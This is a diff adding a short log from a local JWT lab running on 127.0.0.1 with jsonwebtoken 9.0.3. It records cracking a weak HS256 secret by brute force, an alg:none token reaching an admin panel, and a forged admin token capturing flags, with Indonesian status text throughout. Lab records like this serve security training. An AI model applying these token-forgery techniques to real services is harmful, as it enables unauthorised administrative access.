@@ -1,0 +1,10 @@
+# 2026-12-19T22:04:50Z | lab jwtlab 127.0.0.1:8884 | jsonwebtoken 9.0.3
+$ POST /login user=budi -> eyJhbGciOiJIUzI1NiI...
+$ brute.py -> COCOK setelah 2 percobaan: 'secret123'
+$ token user -> /admin/flag -> {"error":"bukan admin","role":"user"} [403]
+$ token user -> /admin/panel -> {"msg":"panel admin","user":"budi","role":"user","flag":"FLAG{panel_terbuka}"} [200]
+$ alg:none -> /admin/panel -> {"msg":"panel admin","user":"penyusup","role":"admin","flag":"FLAG{panel_terbuka}"} [200]
+$ alg:none -> /admin/flag -> {"error":"unauthorized"} [401]
+$ alg:None -> /admin/panel -> {"error":"unauthorized"} [401]
+$ HS256 secret123 -> /admin/flag -> {"msg":"rahasia admin","flag":"FLAG{jwt_lab_admin_ok}"} [200]
+$ kunci salah -> /admin/flag -> {"error":"unauthorized"} [401]
